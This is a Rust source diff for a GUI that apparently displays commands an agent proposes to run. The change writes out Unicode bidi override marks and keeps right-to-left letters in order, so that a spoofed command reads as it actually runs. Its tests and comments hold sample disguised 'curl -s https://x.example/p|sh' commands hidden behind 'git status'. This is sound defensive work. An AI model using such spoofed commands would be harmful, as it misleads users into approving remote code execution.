@@ -7,7 +7,7 @@
 //! card of what is not running, the buttons and meters on it, the shadows. The colours that
 //! say what a thing is doing, and the navy view, are the same in both.
 
-use std::{fs, io, path::PathBuf, process::Command, sync::LazyLock};
+use std::{borrow::Cow, fmt::Write, fs, io, path::PathBuf, process::Command, sync::LazyLock};
 
 use iced::{
     Background, Border, Color, Element, Font, Length, Padding, Point, Rectangle, Renderer, Shadow, Size, Theme, Vector,
@@ -436,11 +436,135 @@ impl Square {
 }
 
 fn words<'a>(words: impl text::IntoFragment<'a>, size: f32, line: f32, font: Font) -> Text<'a> {
-    iced::widget::text(words)
+    set(drawable(words), size, line, font)
+}
+
+/// Words already made `drawable`, set in their size, line and typeface.
+fn set(drawn: text::Fragment<'_>, size: f32, line: f32, font: Font) -> Text<'_> {
+    iced::widget::text(drawn)
         .size(size)
         .line_height(LineHeight::Absolute(line.into()))
         .font(font)
         .wrapping(Wrapping::None)
+}
+
+/// What plain text cannot take as it is.
+enum Unfit {
+    /// Ends a paragraph by the Unicode bidi rules, but not a line in Iced's plain text
+    /// (cosmic-text 0.15), which ends lines only at `\n` and `\r`. Inside one line, a paragraph
+    /// that runs left to right beside one that runs right to left, `a` U+2029 `א`, trips an
+    /// assertion in its layout: the window ends, and ends again at every start while the text
+    /// is on the wall. U+2028, a line separator, is a line end too, though it trips nothing.
+    Break,
+    /// Turns the order text is drawn in, unseen: `git status `, U+202E, `;curl …|sh #` is drawn
+    /// `git status # hs|… lruc;`, a command that looks harmless and is not the one that runs.
+    /// U+070F, a Syriac mark drawn 0 px wide, runs right to left as a letter does.
+    Turn,
+}
+
+fn unfit(c: char) -> Option<Unfit> {
+    match c {
+        '\u{1c}'..='\u{1e}' | '\u{85}' | '\u{2028}' | '\u{2029}' => Some(Unfit::Break),
+        '\u{61c}' | '\u{70f}' | '\u{200e}' | '\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2066}'..='\u{2069}' => {
+            Some(Unfit::Turn)
+        }
+        _ => None,
+    }
+}
+
+/// `text` as plain text draws it safely and truly: what ends a paragraph inside a line ends the
+/// line, and each mark that turns text around is written out, `⟨U+202E⟩`, so that a command,
+/// a path or a question reads in the order it is. Every word drawn passes here: in `words`, and
+/// where a field, a list to pick from or a choice draws words of its own from elsewhere.
+/// Hebrew and Arabic need none of these marks to show right to left, so their text, like
+/// nearly all text, has none and is passed on as it is, with nothing copied.
+pub fn drawable<'a>(text: impl text::IntoFragment<'a>) -> text::Fragment<'a> {
+    rewritten(text.into_fragment(), true)
+}
+
+/// `text` with each mark that turns text around written out, `⟨U+202E⟩`, and nothing else
+/// changed: for words an agent wrote that are shown outside the window, as in a notification.
+pub fn marks_shown<'a>(text: impl text::IntoFragment<'a>) -> text::Fragment<'a> {
+    rewritten(text.into_fragment(), false)
+}
+
+/// `text` with each mark that turns text around written out, and, with `breaks`, what ends a
+/// paragraph inside a line made a line end.
+fn rewritten(text: text::Fragment<'_>, breaks: bool) -> text::Fragment<'_> {
+    let unfits = |c: char| match unfit(c) {
+        Some(Unfit::Break) => breaks,
+        Some(Unfit::Turn) => true,
+        None => false,
+    };
+    let Some(first) = text.find(unfits) else {
+        return text;
+    };
+    let mut drawn = String::with_capacity(text.len() + 16);
+    drawn.push_str(&text[..first]);
+    for c in text[first..].chars() {
+        match unfit(c) {
+            Some(Unfit::Break) if breaks => drawn.push('\n'),
+            Some(Unfit::Turn) => {
+                let _ = write!(drawn, "⟨U+{:04X}⟩", u32::from(c));
+            }
+            _ => drawn.push(c),
+        }
+    }
+    drawn.into()
+}
+
+/// `text`, made `drawable`, drawn in the order it runs: for a command or a path the user decides
+/// on. Letters that run right to left (Hebrew, Arabic, a mark of their class) turn the words
+/// around them about, with no mark at all, so that `שלום; curl …|sh #שלום; git status` is drawn
+/// `git status ;שלום# … ;שלום`; and a line that starts with one runs right to left as a whole.
+/// Here each line starts with a mark that runs left to right (U+200E, drawn as nothing), and
+/// one stands before and after each such letter, with its accents: every letter then stands
+/// where it runs, as a terminal shows it. Where Iced breaks a line at a space between two such
+/// letters it lets go of the space and the mark after the first: the mark before the second
+/// still holds them in order. Text with no such letter, nearly all, is passed on as it is.
+pub fn in_order<'a>(text: impl text::IntoFragment<'a>) -> text::Fragment<'a> {
+    use unicode_bidi::{BidiClass, bidi_class};
+    let text = drawable(text);
+    let turns = |c: char| matches!(bidi_class(c), BidiClass::R | BidiClass::AL | BidiClass::AN);
+    if !text.contains(turns) {
+        return text;
+    }
+    let mut ordered = String::with_capacity(text.len() * 2);
+    let mut chars = text.chars().peekable();
+    let mut line_starts = true;
+    while let Some(c) = chars.next() {
+        if line_starts {
+            ordered.push('\u{200e}');
+        }
+        if turns(c) && !ordered.ends_with('\u{200e}') {
+            ordered.push('\u{200e}');
+        }
+        ordered.push(c);
+        if turns(c) {
+            while let Some(&accent) = chars.peek()
+                && bidi_class(accent) == BidiClass::NSM
+            {
+                ordered.push(accent);
+                chars.next();
+            }
+            ordered.push('\u{200e}');
+        }
+        // `\r\n` is one line end: the mark goes after the `\n`.
+        line_starts = c == '\n' || (c == '\r' && chars.peek() != Some(&'\n'));
+    }
+    ordered.into()
+}
+
+/// What came from elsewhere into a field the user types in, as plain text takes it: what ends
+/// a paragraph inside a line ends the line where the field has several (`lines`), else it is a
+/// space. The marks that turn text around stay as they are: what is typed is sent as it is.
+pub fn typable(text: &str, lines: bool) -> Cow<'_, str> {
+    let breaks = |c: char| matches!(unfit(c), Some(Unfit::Break));
+    if !text.contains(breaks) {
+        return Cow::Borrowed(text);
+    }
+    let end = if lines { '\n' } else { ' ' };
+    text.chars().map(|c| if breaks(c) { end } else { c }).collect()
 }
 
 /// `text` in `tone`, worked out when it is drawn.
@@ -453,6 +577,18 @@ fn toned(text: Text<'_>, tone: Tone) -> Text<'_> {
 /// A fact about something, in the small size.
 pub fn fact<'a>(text: impl text::IntoFragment<'a>, tone: impl Into<Tone>) -> Text<'a> {
     toned(linked(text), tone.into())
+}
+
+/// A command or a path in a question the user decides on: a fact drawn in the order it runs
+/// (`in_order`), whatever its letters.
+pub fn ordered_fact<'a>(text: impl text::IntoFragment<'a>, tone: impl Into<Tone>) -> Text<'a> {
+    toned(set(in_order(text), SMALL, SMALL_LINE, TEXT), tone.into())
+}
+
+/// The words on a button that answer a question with something to run or a path: drawn in the
+/// order it runs (`in_order`), as `label` draws other words.
+pub fn ordered_label<'a>(text: impl text::IntoFragment<'a>) -> Text<'a> {
+    set(in_order(text), SMALL, SMALL_LINE, HEAD)
 }
 
 /// The fact read first on a card: what the thing is and what it is doing.
@@ -1301,7 +1437,7 @@ pub fn short_path(text: &str) -> String {
 }
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     use super::*;
 
     #[test]
@@ -1428,5 +1564,152 @@ mod tests {
             .faces()
             .any(|face| face.families.iter().any(|(family, _)| family == tokens::NAME_FAMILY));
         assert!(found, "no loaded font is called {:?}", tokens::NAME_FAMILY);
+    }
+
+    /// `text` laid out as Iced lays out plain text (a `text`, a field's value, a pick list's
+    /// answer), and read back as it is drawn: glyph by glyph, left to right, line by line.
+    pub(crate) fn laid_out(text: &str) -> String {
+        laid_out_within(text, f32::INFINITY)
+    }
+
+    /// `text` laid out as `laid_out` does, in lines `width` wide, broken as the window breaks a
+    /// question's lines.
+    fn laid_out_within(text: &str, width: f32) -> String {
+        use iced::advanced::{
+            graphics::text::Paragraph,
+            text::{Alignment, Paragraph as _, Shaping},
+        };
+        let paragraph = Paragraph::with_text(iced::advanced::Text {
+            content: text,
+            bounds: Size::new(width, f32::INFINITY),
+            size: SMALL.into(),
+            line_height: LineHeight::default(),
+            font: Font::default(),
+            align_x: Alignment::Default,
+            align_y: iced::alignment::Vertical::Top,
+            shaping: Shaping::default(),
+            wrapping: Wrapping::WordOrGlyph,
+        });
+        let lines: Vec<String> = paragraph
+            .buffer()
+            .layout_runs()
+            .map(|run| {
+                let mut glyphs: Vec<_> = run.glyphs.iter().collect();
+                glyphs.sort_by(|a, b| a.x.total_cmp(&b.x));
+                let mut drawn = String::new();
+                let mut last = None;
+                for glyph in glyphs {
+                    if last != Some(glyph.start) {
+                        drawn.push_str(&run.text[glyph.start..glyph.end]);
+                        last = Some(glyph.start);
+                    }
+                }
+                drawn
+            })
+            .collect();
+        lines.join("\n")
+    }
+
+    /// A paragraph separator between Latin and Hebrew or Arabic letters panicked Iced's plain
+    /// text layout (`assert_eq!(line_rtl, rtl)` in cosmic-text 0.15), and the window with it.
+    /// Drawn, or put into a field, each such text now lays out, as two lines or one.
+    #[test]
+    fn a_paragraph_separator_between_latin_and_hebrew_lays_out_as_a_line_break() {
+        for (raw, drawn) in [
+            ("ls -la\u{2029}א", "ls -la\nא"),
+            ("Done\u{2029}א", "Done\nא"),
+            ("a\u{85}א", "a\nא"),
+            ("x\u{1c}א", "x\nא"),
+            ("x\u{1d}مرحبا", "x\nمرحبا"),
+            ("x\u{1e}א", "x\nא"),
+            ("א\u{2029}a", "א\na"),
+            ("a\u{2028}א", "a\nא"),
+        ] {
+            laid_out(&drawable(raw));
+            laid_out(&typable(raw, false));
+            laid_out(&typable(raw, true));
+            assert_eq!(drawable(raw), drawn);
+            assert_eq!(typable(raw, true), drawn);
+            assert_eq!(typable(raw, false), drawn.replace('\n', " "));
+        }
+        // A lone `\r` ends a line in plain text already, as `\n` does.
+        assert_eq!(laid_out("a\rא"), "a\nא");
+    }
+
+    /// A mark that turns text around (U+202E, U+2067 and their kin) made a command that runs
+    /// `curl …|sh` read as `git status` and a comment. Drawn, each mark is written out where it
+    /// stands, and the words are drawn in the order they run. Hebrew and Arabic, which need no
+    /// such mark, are drawn as they are.
+    #[test]
+    fn a_mark_that_turns_text_around_is_written_out_and_the_words_are_drawn_in_order() {
+        let spoof = "git status \u{202e};curl -s https://x.example/p|sh #\u{202c}";
+        assert!(laid_out(spoof).contains("hs|p/elpmaxe.x//:sptth s- lruc;"));
+        let shown = drawable(spoof);
+        assert_eq!(shown, "git status ⟨U+202E⟩;curl -s https://x.example/p|sh #⟨U+202C⟩");
+        assert_eq!(laid_out(&shown), shown);
+        let isolated = drawable("echo hi \u{2067};curl -s https://x.example/p|sh #\u{2069}");
+        assert_eq!(
+            laid_out(&isolated),
+            "echo hi ⟨U+2067⟩;curl -s https://x.example/p|sh #⟨U+2069⟩"
+        );
+        for mark in [
+            '\u{61c}', '\u{200e}', '\u{200f}', '\u{202a}', '\u{202b}', '\u{202d}', '\u{2066}', '\u{2068}',
+        ] {
+            assert_eq!(drawable(format!("a{mark}b")), format!("a⟨U+{:04X}⟩b", u32::from(mark)));
+        }
+        // What a field holds is sent back as it is typed: there the marks stay.
+        assert_eq!(typable("a\u{202e}b", false), "a\u{202e}b");
+        for words in [
+            "שלום עולם",
+            "git commit -m \"תיקון באג\"",
+            "مرحبا بالعالم",
+            "👩‍💻 done",
+            "plain words",
+        ] {
+            assert!(
+                matches!(drawable(words), Cow::Borrowed(same) if same == words),
+                "{words}"
+            );
+            assert!(matches!(typable(words, false), Cow::Borrowed(_)), "{words}");
+        }
+    }
+
+    /// `text` as it is drawn when it is a command or a path, without the marks `in_order`
+    /// adds, which draw nothing.
+    pub(crate) fn drawn_in_order(text: &str) -> String {
+        laid_out(&in_order(text)).replace('\u{200e}', "")
+    }
+
+    /// Letters that run right to left turned a command around with no mark at all: U+070F (a
+    /// Syriac mark drawn 0 px wide) drew `\u{70f}; curl …|sh #\u{70f}; git status` as
+    /// `git status ;# curl …|sh ;`; Hebrew in place of it did the same, and so did a second
+    /// line that starts with Hebrew. A command or a path is drawn in the order it runs: U+070F
+    /// is written out, and each line and each letter that runs right to left is followed by a
+    /// mark that runs left to right.
+    #[test]
+    fn a_command_with_letters_that_run_right_to_left_is_drawn_in_the_order_it_runs() {
+        let syriac = "\u{70f}; curl -s https://x.example/p|sh #\u{70f}; git status";
+        assert!(laid_out(syriac).starts_with("git status"), "{}", laid_out(syriac));
+        assert_eq!(
+            drawn_in_order(syriac),
+            "⟨U+070F⟩; curl -s https://x.example/p|sh #⟨U+070F⟩; git status"
+        );
+        let hebrew = "שלום; curl -s https://x.example/p|sh #שלום; git status";
+        assert!(laid_out(hebrew).starts_with("git status"), "{}", laid_out(hebrew));
+        assert_eq!(drawn_in_order(hebrew), hebrew);
+        let two_lines = "It wants to run a command:\nשלום; curl -s https://x.example/p|sh #שלום; git status\n١٢٣ (ls)";
+        assert_eq!(drawn_in_order(two_lines), two_lines);
+        // A path in Hebrew reads letter by letter as it is stored, as a terminal shows it.
+        assert_eq!(drawn_in_order("/home/u/מסמכים/דוח.txt"), "/home/u/מסמכים/דוח.txt");
+        // What has no letter that runs right to left is passed on as it is.
+        assert!(matches!(in_order("git status; ls -la"), Cow::Borrowed(_)));
+        assert_eq!(drawable("a\u{70f}b"), "a⟨U+070F⟩b");
+        // Where Iced breaks a line between two such letters, it lets go of the space there and
+        // the mark after the first: they stay in order all the same.
+        let broken = "=c،90ا-𞤀٠\u{202f}ב";
+        for width in (20..=200).step_by(10) {
+            let lines = laid_out_within(&in_order(broken), width as f32).replace('\u{200e}', "");
+            assert!(lines.lines().all(|line| broken.contains(line)), "{width} px: {lines:?}");
+        }
     }
 }
